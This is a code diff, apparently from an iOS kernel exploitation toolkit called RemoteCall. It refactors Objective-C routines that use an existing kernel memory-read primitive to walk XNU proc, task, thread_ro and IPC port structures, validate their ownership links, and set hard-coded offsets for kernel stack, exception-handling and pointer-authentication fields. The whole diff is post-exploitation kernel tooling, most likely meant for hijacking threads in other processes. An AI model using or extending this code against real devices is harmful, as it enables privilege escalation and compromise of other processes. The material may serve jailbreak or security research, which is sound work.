@@ -177,100 +177,38 @@ static BOOL RCResolveProc(const RCDemoLayout *layout, pid_t wanted,
         @"PID %d is absent from its kernel hash bucket", wanted]);
 }
 
-static BOOL RCResolveTaskAndThread(RCDemoLayout *layout, NSString **error)
+static BOOL RCResolveTask(
+    const RCDemoLayout *layout, uint64_t proc,
+    uint64_t *taskOut, NSString **error)
 {
-    uint64_t procRO = 0;
-    uint64_t task = 0;
-    uint64_t thread = 0;
-    uint64_t selectedThread = 0;
-    uint64_t selectedTRO = 0;
-    uint32_t selectedThreadTRO = 0;
-    uint32_t selectedThreadROProc = 0;
-    size_t matches = 0;
-
-    // These proc, task, and thread_ro fields are common to every supported
-    // XNU family. Follow only those owned objects. The thread queue link is
-    // checked before a candidate thread_ro pointer is dereferenced.
-    if (!RCReadPointer(layout->self_proc + RCProcROOffset,
-                       layout->kernel_va_bits, &procRO) ||
-        !RCReadPointer(procRO + RCProcROTaskOffset,
-                       layout->kernel_va_bits, &task) ||
-        !RCReadPointer(task + RCTaskThreadsOffset,
-                       layout->kernel_va_bits, &thread)) {
-        return RCFail(error, @"live proc/task/thread anchors did not resolve");
-    }
-    for (uint32_t threadTRO = 0x408; threadTRO <= 0x428;
-         threadTRO += 8) {
-        uint32_t chain = threadTRO - 0x10;
-        uint64_t predecessor = 0;
-        if (!RCReadPointer(thread + chain + 8, layout->kernel_va_bits,
-                           &predecessor) ||
-            predecessor != task + RCTaskThreadsOffset) continue;
-        uint64_t tro = 0;
-        uint64_t owner = 0;
-        uint64_t ownerTask = 0;
-        if (!RCReadPointer(thread + threadTRO, layout->kernel_va_bits, &tro) ||
-            !RCReadPointer(tro + RCThreadROOwnerOffset,
-                           layout->kernel_va_bits, &owner) ||
-            !RCReadPointer(tro + RCThreadROTaskOffset,
-                           layout->kernel_va_bits, &ownerTask) ||
-            owner != thread || ownerTask != task) continue;
-        for (uint32_t troProc = 0x18; troProc <= 0x20; troProc += 8) {
-            uint64_t ownerProc = 0;
-            if (!RCReadPointer(tro + troProc, layout->kernel_va_bits,
-                               &ownerProc) ||
-                ownerProc != layout->self_proc) continue;
-            ++matches;
-            selectedThread = thread;
-            selectedTRO = tro;
-            selectedThreadTRO = threadTRO;
-            selectedThreadROProc = troProc;
-        }
-    }
-    if (matches != 1) {
-        return RCFail(error, [NSString stringWithFormat:
-            @"live proc/task/thread layout is ambiguous (%zu matches)",
-            matches]);
-    }
-
-    uint32_t threadChain = selectedThreadTRO - 0x10;
+    uint64_t procRO = 0, task = 0, thread = 0, tro = 0;
+    uint64_t owner = 0, ownerProc = 0, ownerTask = 0, predecessor = 0;
     uint32_t ctid = 0;
-    uint64_t troOwner = 0;
-    uint64_t troTask = 0;
-    if (!RCRead(selectedThread + layout->thread_ctid,
-                &ctid, sizeof(ctid)) || ctid == 0 ||
-        !RCReadPointer(selectedTRO, layout->kernel_va_bits, &troOwner) ||
-        !RCReadPointer(selectedTRO + RCThreadROTaskOffset,
-                       layout->kernel_va_bits, &troTask) ||
-        troOwner != selectedThread || troTask != task) {
-        return RCFail(error, @"live thread relationship validation failed");
+    if (!layout || !taskOut ||
+        !RCKernelPointer(proc, layout->kernel_va_bits) ||
+        !RCReadPointer(proc + layout->proc_ro,
+                       layout->kernel_va_bits, &procRO) ||
+        !RCReadPointer(procRO + layout->proc_ro_task,
+                       layout->kernel_va_bits, &task) ||
+        !RCReadPointer(task + layout->task_threads,
+                       layout->kernel_va_bits, &thread) ||
+        !RCReadPointer(thread + layout->thread_t_tro,
+                       layout->kernel_va_bits, &tro) ||
+        !RCReadPointer(tro + layout->thread_ro_owner,
+                       layout->kernel_va_bits, &owner) ||
+        !RCReadPointer(tro + layout->thread_ro_proc,
+                       layout->kernel_va_bits, &ownerProc) ||
+        !RCReadPointer(tro + layout->thread_ro_task,
+                       layout->kernel_va_bits, &ownerTask) ||
+        !RCReadPointer(thread + layout->thread_task_threads + 8,
+                       layout->kernel_va_bits, &predecessor) ||
+        !RCRead(thread + layout->thread_ctid, &ctid, sizeof(ctid)) ||
+        owner != thread || ownerProc != proc || ownerTask != task ||
+        predecessor != task + layout->task_threads || ctid == 0) {
+        return RCFail(error,
+            @"proc, task, thread, and thread-ro ownership did not match");
     }
-
-    layout->self_task = task;
-    layout->proc_ro = RCProcROOffset;
-    layout->proc_ro_task = RCProcROTaskOffset;
-    layout->task_threads = RCTaskThreadsOffset;
-    layout->thread_task_threads = threadChain;
-    layout->thread_t_tro = selectedThreadTRO;
-    layout->thread_ro_owner = RCThreadROOwnerOffset;
-    layout->thread_ro_proc = selectedThreadROProc;
-    layout->thread_ro_task = RCThreadROTaskOffset;
-    layout->thread_ro_exc_actions = RCThreadROTaskOffset + 8;
-
-    layout->thread_mach_exc_os_reason = threadChain - 0x50;
-    layout->thread_mach_exc_type = layout->thread_mach_exc_os_reason + 4;
-    layout->thread_mach_exc_code = layout->thread_mach_exc_os_reason + 8;
-    layout->thread_mach_exc_subcode =
-        layout->thread_mach_exc_os_reason + 0x10;
-    layout->thread_options = 0xc8;
-    layout->thread_machine_flags = 0x100;
-    layout->thread_machine_kstackptr = 0x150;
-    layout->thread_rop_pid = layout->kernel_va_bits == 42 ? 0x1d0 : 0;
-    layout->thread_jop_pid = layout->thread_rop_pid ?
-        layout->thread_rop_pid + 8 : 0;
-    layout->arm_kernel_saved_state_sp = 0x60;
-    layout->target = layout->kernel_va_bits == 42 ?
-        RCDemoTargetDuo : RCDemoTargetLegacy;
+    *taskOut = task;
     return YES;
 }
 
@@ -281,28 +219,23 @@ static BOOL RCResolveIPC(RCDemoLayout *layout, NSString **error)
     uint64_t rawTable = 0;
     uint64_t port = 0;
     uint64_t object = 0;
-    if (!RCReadPointer(layout->self_task + RCTaskItkSpaceOffset,
+    if (!RCReadPointer(layout->self_task + layout->task_itk_space,
                        layout->kernel_va_bits, &space) ||
-        !RCRead(space + RCIPCSpaceTableOffset, &rawTable,
+        !RCRead(space + layout->ipc_space_table, &rawTable,
                 sizeof(rawTable))) {
         return RCFail(error, @"live task IPC anchors did not resolve");
     }
     uint64_t table = RCDecodeSMRPointer(rawTable, layout->kernel_va_bits);
     uint64_t entry = table +
-        ((uint64_t)(uint32_t)taskPort >> 8) * RCIPCEntrySize;
+        ((uint64_t)(uint32_t)taskPort >> 8) * layout->ipc_entry_size;
     if (!RCKernelPointer(table, layout->kernel_va_bits) ||
-        !RCReadPointer(entry + RCIPCEntryObjectOffset,
+        !RCReadPointer(entry + layout->ipc_entry_object,
                        layout->kernel_va_bits, &port) ||
-        !RCReadPointer(port + RCIPCPortKobjectOffset,
+        !RCReadPointer(port + layout->ipc_port_kobject,
                        layout->kernel_va_bits, &object) ||
         object != layout->self_task) {
         return RCFail(error, @"live task port did not point back to its task");
     }
-    layout->task_itk_space = RCTaskItkSpaceOffset;
-    layout->ipc_space_table = RCIPCSpaceTableOffset;
-    layout->ipc_entry_size = RCIPCEntrySize;
-    layout->ipc_entry_object = RCIPCEntryObjectOffset;
-    layout->ipc_port_kobject = RCIPCPortKobjectOffset;
     return YES;
 }
 
@@ -324,25 +257,15 @@ static BOOL RCDyldSharedCacheSlide(uint32_t *slide)
 static BOOL RCResolveSharedCacheSlide(RCDemoLayout *layout, NSString **error)
 {
     uint32_t liveSlide = 0;
-    if (!RCDyldSharedCacheSlide(&liveSlide) || liveSlide == 0) {
-        return RCFail(error, @"could not read the live shared-cache slide");
+    uint32_t kernelSlide = 0;
+    if (!layout->task_shared_region_slide ||
+        !RCDyldSharedCacheSlide(&liveSlide) || liveSlide == 0 ||
+        !RCRead(layout->self_task + layout->task_shared_region_slide,
+                &kernelSlide, sizeof(kernelSlide)) ||
+        kernelSlide != liveSlide) {
+        return RCFail(error,
+            @"task shared-cache slide did not match the live process");
     }
-    size_t matches = 0;
-    uint32_t selected = 0;
-    for (uint32_t offset = 0x620; offset <= 0x660; offset += 4) {
-        uint32_t value = 0;
-        if (RCRead(layout->self_task + offset, &value, sizeof(value)) &&
-            value == liveSlide) {
-            ++matches;
-            selected = offset;
-        }
-    }
-    if (matches != 1) {
-        return RCFail(error, [NSString stringWithFormat:
-            @"live task shared-cache slide is ambiguous (%zu matches)",
-            matches]);
-    }
-    layout->task_shared_region_slide = selected;
     return YES;
 }
 
@@ -364,12 +287,43 @@ BOOL RCDemoResolveTarget(NSString **error)
     layout.thread_ipc_active = stack.threadIPCActiveOffset;
     layout.thread_ast = stack.threadASTOffset;
     layout.task_exc_guard = stack.taskExcGuardOffset;
+    layout.task_shared_region_slide = stack.taskSharedRegionSlideOffset;
     layout.exception_action_size = stack.exceptionActionSize;
     layout.kernel_va_bits = (info.kernelBase >> 40) == 0xffffff ? 39 : 42;
+    layout.target = layout.kernel_va_bits == 42 ?
+        RCDemoTargetDuo : RCDemoTargetLegacy;
     layout.proc_pid = RCProcPIDOffset;
+    layout.proc_ro = RCProcROOffset;
     layout.proc_pid_hash_link = RCProcPIDHashLinkOffset;
+    layout.proc_ro_task = RCProcROTaskOffset;
+    layout.task_threads = RCTaskThreadsOffset;
+    layout.task_itk_space = RCTaskItkSpaceOffset;
+    if (stack.threadMutexOffset < 0x88) {
+        return RCFail(error, @"RemoteCall thread offsets are invalid");
+    }
+    layout.thread_t_tro = stack.threadMutexOffset - 0x28;
+    layout.thread_task_threads = layout.thread_t_tro - 0x10;
+    layout.thread_options = 0xc8;
+    layout.thread_machine_flags = 0x100;
+    layout.thread_machine_kstackptr = 0x150;
+    layout.thread_rop_pid = layout.kernel_va_bits == 42 ? 0x1d0 : 0;
+    layout.thread_jop_pid = layout.thread_rop_pid ? 0x1d8 : 0;
+    layout.thread_mach_exc_os_reason =
+        layout.thread_task_threads - 0x50;
+    layout.thread_mach_exc_type = layout.thread_mach_exc_os_reason + 4;
+    layout.thread_mach_exc_code = layout.thread_mach_exc_os_reason + 8;
+    layout.thread_mach_exc_subcode = layout.thread_mach_exc_os_reason + 0x10;
+    layout.thread_ro_owner = RCThreadROOwnerOffset;
+    layout.thread_ro_proc = 0x18;
+    layout.thread_ro_task = RCThreadROTaskOffset;
+    layout.thread_ro_exc_actions = RCThreadROTaskOffset + 8;
+    layout.arm_kernel_saved_state_sp = 0x60;
+    layout.ipc_space_table = RCIPCSpaceTableOffset;
+    layout.ipc_entry_object = RCIPCEntryObjectOffset;
+    layout.ipc_entry_size = RCIPCEntrySize;
+    layout.ipc_port_kobject = RCIPCPortKobjectOffset;
     if (!RCResolveProc(&layout, getpid(), &layout.self_proc, error) ||
-        !RCResolveTaskAndThread(&layout, error) ||
+        !RCResolveTask(&layout, layout.self_proc, &layout.self_task, error) ||
         !RCResolveIPC(&layout, error) ||
         (layout.target == RCDemoTargetDuo &&
          !RCResolveSharedCacheSlide(&layout, error))) {
@@ -403,37 +357,10 @@ BOOL RCDemoResolveProcByPID(pid_t pid, uint64_t *proc, NSString **error)
 BOOL RCDemoResolveTaskForProc(uint64_t proc, uint64_t *task,
                               NSString **error)
 {
-    if (!gLayoutReady || !RCKernelPointer(proc, gLayout.kernel_va_bits) ||
-        !task) {
+    if (!gLayoutReady) {
         return RCFail(error, @"RemoteCall layout is not ready");
     }
-    uint64_t procRO = 0;
-    uint64_t candidate = 0;
-    uint64_t thread = 0;
-    uint64_t tro = 0;
-    uint64_t ownerProc = 0;
-    uint64_t ownerTask = 0;
-    uint64_t predecessor = 0;
-    if (!RCReadPointer(proc + gLayout.proc_ro, gLayout.kernel_va_bits,
-                       &procRO) ||
-        !RCReadPointer(procRO + gLayout.proc_ro_task,
-                       gLayout.kernel_va_bits, &candidate) ||
-        !RCReadPointer(candidate + gLayout.task_threads,
-                       gLayout.kernel_va_bits, &thread) ||
-        !RCReadPointer(thread + gLayout.thread_t_tro,
-                       gLayout.kernel_va_bits, &tro) ||
-        !RCReadPointer(tro + gLayout.thread_ro_proc,
-                       gLayout.kernel_va_bits, &ownerProc) ||
-        !RCReadPointer(tro + gLayout.thread_ro_task,
-                       gLayout.kernel_va_bits, &ownerTask) ||
-        !RCReadPointer(thread + gLayout.thread_task_threads + 8,
-                       gLayout.kernel_va_bits, &predecessor) ||
-        ownerProc != proc || ownerTask != candidate ||
-        predecessor != candidate + gLayout.task_threads) {
-        return RCFail(error, @"proc/task/thread relationship did not match");
-    }
-    *task = candidate;
-    return YES;
+    return RCResolveTask(&gLayout, proc, task, error);
 }
 
 pid_t RCDemoPIDForName(const char *name)
